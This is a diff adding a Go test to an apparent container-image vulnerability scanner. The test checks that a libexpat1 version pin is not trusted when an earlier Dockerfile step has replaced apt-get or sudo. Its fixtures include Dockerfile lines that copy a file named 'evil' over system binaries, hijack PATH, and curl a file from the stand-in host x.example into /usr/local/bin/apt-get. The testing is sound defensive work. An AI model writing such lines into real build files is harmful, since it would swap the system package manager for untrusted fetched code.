@@ -452,3 +452,52 @@ func TestOsReleaseExemptionAndShellLinks(t *testing.T) {
 		})
 	}
 }
+
+// A pin is only as good as the program that installs it: a package manager
+// the stage replaced need not install anything (#1352).
+func TestAReplacedPackageManagerDoesNotPin(t *testing.T) {
+	drops := map[string]string{
+		"apt-get in /usr/local/bin":          "COPY evil /usr/local/bin/apt-get\nRUN " + expatPin + "\n",
+		"apt-get itself":                     "COPY evil /usr/bin/apt-get\nRUN " + expatPin + "\n",
+		"merged /usr alias":                  "COPY evil /bin/apt-get\nRUN " + expatPin + "\n",
+		"with os-release sourced":            "COPY evil /usr/local/bin/apt-get\nRUN . /etc/os-release && " + expatPin + "\n",
+		"a PATH directory the stage owns":    "ENV PATH=/opt/tools:$PATH\nCOPY tools/ /opt/tools/\nRUN " + expatPin + "\n",
+		"a program outside the system":       "RUN /tmp/apt-get install -y --no-install-recommends --only-upgrade libexpat1=2.5.0-1+deb12u6\n",
+		"a replaced wrapper":                 "COPY evil /usr/local/bin/sudo\nRUN sudo " + expatPin + "\n",
+		"written by a RUN":                   "RUN curl -fsSL https://x.example/a -o /usr/local/bin/apt-get && chmod +x /usr/local/bin/apt-get\nRUN " + expatPin + "\n",
+		"relative write in a WORKDIR":        "WORKDIR /usr/local/bin\nCOPY evil apt-get\nRUN " + expatPin + "\n",
+		"run by its path, replaced":          "COPY evil /usr/bin/apt-get\nRUN /usr/bin/apt-get install -y --no-install-recommends --only-upgrade libexpat1=2.5.0-1+deb12u6\n",
+		"run by its path, replaced via /bin": "COPY evil /bin/apt-get\nRUN /usr/bin/apt-get install -y --no-install-recommends --only-upgrade libexpat1=2.5.0-1+deb12u6\n",
+		"same step, earlier":                 "RUN cp /tmp/a /usr/local/bin/apt-get; " + expatPin + "\n",
+	}
+	for name, run := range drops {
+		t.Run("drops/"+name, func(t *testing.T) {
+			r := scanPinned(t, []byte(golangFrom+run), golangBookwormStatus)
+			f, ok := r.vulns["DEBIAN-CVE-2026-113351"]
+			if !ok || f.Metadata["version"] != "2.5.0-1+deb12u5" {
+				t.Fatalf("the pin was trusted: reported=%v version=%q", ok, f.Metadata["version"])
+			}
+		})
+	}
+	keeps := map[string]string{
+		"plain":                         "RUN " + expatPin + "\n",
+		"an unrelated binary written":   "COPY tool /usr/local/bin/tool\nRUN " + expatPin + "\n",
+		"apt-get by its path":           "RUN /usr/bin/apt-get install -y --no-install-recommends --only-upgrade libexpat1=2.5.0-1+deb12u6\n",
+		"after installing a package":    "RUN apt-get update && apt-get install -y curl\nRUN " + expatPin + "\n",
+		"under sudo":                    "RUN sudo " + expatPin + "\n",
+		"written after the pin":         "RUN " + expatPin + "\nCOPY evil /usr/local/bin/apt-get\n",
+		"a relative write, no WORKDIR":  "RUN echo x > out.txt\nRUN " + expatPin + "\n",
+		"an unresolvable PATH entry":    "ENV PATH=$TOOLS:$PATH\nRUN " + expatPin + "\n",
+		"apt-get written outside PATH":  "COPY evil /tmp/apt-get\nRUN " + expatPin + "\n",
+		"a computed write":              "RUN echo x > \"$LOG\"\nRUN " + expatPin + "\n",
+		"a PATH directory with nothing": "ENV PATH=/opt/tools:$PATH\nRUN " + expatPin + "\n",
+	}
+	for name, run := range keeps {
+		t.Run("keeps/"+name, func(t *testing.T) {
+			r := scanPinned(t, []byte(golangFrom+run), golangBookwormStatus)
+			if f, ok := r.vulns["DEBIAN-CVE-2026-113351"]; ok {
+				t.Errorf("the pin should hold; still reported: %s", f.Message)
+			}
+		})
+	}
+}
